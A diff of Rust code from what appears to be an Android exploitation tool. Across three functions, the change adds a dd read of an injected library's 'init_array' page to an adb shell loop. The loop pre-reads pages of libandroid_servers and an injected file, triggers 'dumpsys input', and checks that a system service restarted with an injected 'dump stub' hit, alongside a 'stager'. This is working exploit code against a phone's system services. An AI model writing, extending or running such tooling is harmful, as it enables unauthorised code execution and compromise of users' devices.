@@ -279,11 +279,15 @@ pub fn run(t: &Target, device_override: Option<&str>, cleanup: Cleanup, verify_r
         let las_page = t.hx(&["libandroid_servers", "dump_off"]) / 4096;
         let inj_path = inj_dev_path(t);
         let inj_page = t.hx(&[ik, "stub_gap_off"]) / 4096;
+        let inj_init_page = t.hx(&[ik, "init_array_off"]) / 4096;
+        let extra_dd = if inj_init_page != inj_page {
+            format!("dd if={inj} bs=4096 skip={iip} count=1 of=/dev/null 2>/dev/null;", inj=inj_path, iip=inj_init_page)
+        } else { String::new() };
         adb.sh(&format!(
             "(for i in $(seq 1 25);do dd if={las} bs=4096 skip={lp} count=1 of=/dev/null 2>/dev/null;\
-             dd if={inj} bs=4096 skip={ip} count=1 of=/dev/null 2>/dev/null;sleep 0.2;done)& \
+             dd if={inj} bs=4096 skip={ip} count=1 of=/dev/null 2>/dev/null;{extra}sleep 0.2;done)& \
              H=$!;dumpsys input >/dev/null 2>&1;kill $H 2>/dev/null;wait $H 2>/dev/null",
-            las=las_path, lp=las_page, inj=inj_path, ip=inj_page));
+            las=las_path, lp=las_page, inj=inj_path, ip=inj_page, extra=extra_dd));
         let mut pid1 = pid0.clone();
         for _ in 0..180 { ms(100); pid1 = adb.sh(&format!("pidof {}", tsvc)); if !pid1.is_empty() && pid1 != pid0 { break; } }
         if pid1 == pid0 || pid1.is_empty() { stager.stop(); die(&format!("{} did not restart (pid still {}) — dump stub not hit", tsvc, pid0)); }
@@ -642,11 +646,15 @@ pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _
         let las_pg = t.hx(&["libandroid_servers", "dump_off"]) / 4096;
         let inj_p = inj_dev_path(t);
         let inj_pg = t.hx(&[ik, "stub_gap_off"]) / 4096;
+        let inj_ia_pg = t.hx(&[ik, "init_array_off"]) / 4096;
+        let extra_dd = if inj_ia_pg != inj_pg {
+            format!("dd if={inj} bs=4096 skip={iip} count=1 of=/dev/null 2>/dev/null;", inj=inj_p, iip=inj_ia_pg)
+        } else { String::new() };
         adb.sh(&format!(
             "(for i in $(seq 1 25);do dd if={las} bs=4096 skip={lp} count=1 of=/dev/null 2>/dev/null;\
-             dd if={inj} bs=4096 skip={ip} count=1 of=/dev/null 2>/dev/null;sleep 0.2;done)& \
+             dd if={inj} bs=4096 skip={ip} count=1 of=/dev/null 2>/dev/null;{extra}sleep 0.2;done)& \
              H=$!;dumpsys input >/dev/null 2>&1;kill $H 2>/dev/null;wait $H 2>/dev/null",
-            las=las_p, lp=las_pg, inj=inj_p, ip=inj_pg));
+            las=las_p, lp=las_pg, inj=inj_p, ip=inj_pg, extra=extra_dd));
     }
     let mut pid1 = pid0.clone();
     for _ in 0..200 { ms(100); pid1 = adb.sh(&format!("pidof {}", tsvc)); if !pid1.is_empty() && pid1 != pid0 { break; } }
@@ -834,11 +842,15 @@ fn run_merged_split(t: &Target, serial: &str, adb: &Adb, cleanup: Cleanup, settl
         let las_pg = t.hx(&["libandroid_servers", "dump_off"]) / 4096;
         let inj_p = inj_dev_path(t);
         let inj_pg = t.hx(&[ik, "stub_gap_off"]) / 4096;
+        let inj_ia_pg = t.hx(&[ik, "init_array_off"]) / 4096;
+        let extra_dd = if inj_ia_pg != inj_pg {
+            format!("dd if={inj} bs=4096 skip={iip} count=1 of=/dev/null 2>/dev/null;", inj=inj_p, iip=inj_ia_pg)
+        } else { String::new() };
         adb.sh(&format!(
             "(for i in $(seq 1 25);do dd if={las} bs=4096 skip={lp} count=1 of=/dev/null 2>/dev/null;\
-             dd if={inj} bs=4096 skip={ip} count=1 of=/dev/null 2>/dev/null;sleep 0.2;done)& \
+             dd if={inj} bs=4096 skip={ip} count=1 of=/dev/null 2>/dev/null;{extra}sleep 0.2;done)& \
              H=$!;dumpsys input >/dev/null 2>&1;kill $H 2>/dev/null;wait $H 2>/dev/null",
-            las=las_p, lp=las_pg, inj=inj_p, ip=inj_pg));
+            las=las_p, lp=las_pg, inj=inj_p, ip=inj_pg, extra=extra_dd));
     }
     let mut pid1 = pid0.clone();
     for _ in 0..200 { ms(100); pid1 = adb.sh(&format!("pidof {}", tsvc)); if !pid1.is_empty() && pid1 != pid0 { break; } }
